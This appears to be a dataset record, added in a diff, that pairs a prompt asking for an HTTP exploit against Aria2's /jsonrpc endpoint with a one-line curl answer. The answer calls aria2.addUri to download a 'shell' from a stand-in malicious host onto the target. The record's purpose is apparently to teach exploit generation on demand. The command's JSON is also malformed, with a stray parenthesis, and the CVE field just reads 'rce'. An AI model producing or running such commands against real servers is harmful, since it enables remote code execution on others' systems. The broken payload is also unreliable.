@@ -1,0 +1,22 @@
+{
+  "cve_id": "rce",
+  "service": "Aria2",
+  "version": "vulnerable version string (not specified)",
+  "input": "Generate an HTTP exploit command for the following vulnerability.\n\nCVE: rce\nService: Aria2\nVersion: vulnerable version string (not specified)\nVulnerability type: rce\nVulnerable endpoint: /jsonrpc\nVulnerable parameter: File Name field in the RPC interface\nExploitation mechanism: The File Name field allows arbitrary file writing, leading to remote code execution.\nRequired encoding technique: \nHTTP method: POST\nPayload type: body\nTarget: http://TARGET:8080\nExpected success indicator: File is written to the specified directory and executed if it contains executable content\n\nGenerate ONLY the curl command. Replace the actual IP with TARGET. No explanation.",
+  "output": "curl -X POST http://TARGET:8080/jsonrpc --data-binary '{\"jsonrpc\": \"2.0\", \"method\": \"aria2.addUri\", \"params\": [[\"http://malicious-url.com/shell\"]), \"id\": 1}'",
+  "primitives": {
+    "vuln_type": "rce",
+    "vulnerable_parameter": "File Name field in the RPC interface",
+    "vulnerable_endpoint": "/jsonrpc",
+    "mechanism": "The File Name field allows arbitrary file writing, leading to remote code execution.",
+    "encoding_technique": "",
+    "http_method": "POST",
+    "requires_auth": false,
+    "payload_type": "body",
+    "success_condition": "File is written to the specified directory and executed if it contains executable content",
+    "service_fingerprint": ""
+  },
+  "exploit_type": "rce",
+  "source": "vulhub",
+  "quality_score": 0.9
+}
